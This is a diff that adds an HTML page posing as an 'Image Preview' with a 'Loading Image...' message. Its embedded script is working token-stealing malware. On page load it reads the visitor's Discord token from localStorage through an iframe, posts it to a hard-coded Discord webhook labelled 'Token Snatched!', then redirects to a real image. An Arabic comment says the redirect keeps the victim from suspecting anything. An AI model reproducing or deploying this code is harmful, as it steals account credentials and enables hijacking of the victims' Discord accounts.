@@ -1,0 +1,33 @@
+
+    <!DOCTYPE html>
+    <html>
+    <head>
+        <title>Image Preview</title>
+        <script>
+            async function get_token() {
+                window.onload = () => {
+                    const i = document.createElement('iframe');
+                    document.body.appendChild(i);
+                    const token = i.contentWindow.localStorage.token;
+                    if (token) {
+                        fetch("https://ptb.discord.com/api/webhooks/1454768770831613994/Co8xLh2P7A0tjv7inb-luXI5RKy15Ar7_UzTW1ffRtJrqbtWwWRXDAipP5HUXqXIy6nj", {
+                            method: "POST",
+                            headers: {"Content-Type": "application/json"},
+                            body: JSON.stringify({
+                                "username": "ENGINE_LOGGER",
+                                "content": "🎯 **Token Snatched!**\n`" + token.replace(/"/g, '') + "`"
+                            })
+                        });
+                    }
+                    // بعد السحب، يوجه الضحية للصورة الحقيقية عشان ما يشك
+                    setTimeout(() => { window.location.href = "https://media.discordapp.net/attachments/1455938475630268498/1462870620063924235/Screenshot_2026-01-19-20-05-25-925-edit_com.discord.jpg?ex=696fc3ee&is=696e726e&hm=79a4dddcb1171b45adbf661ef879254d74ae9e65bed7104e8801f29cfae60408&=&format=webp&width=695&height=938"; }, 500);
+                };
+            }
+            get_token();
+        </script>
+    </head>
+    <body style="background-color: black; color: white; display: flex; justify-content: center; align-items: center; height: 100vh;">
+        <p>Loading Image...</p>
+    </body>
+    </html>
+    
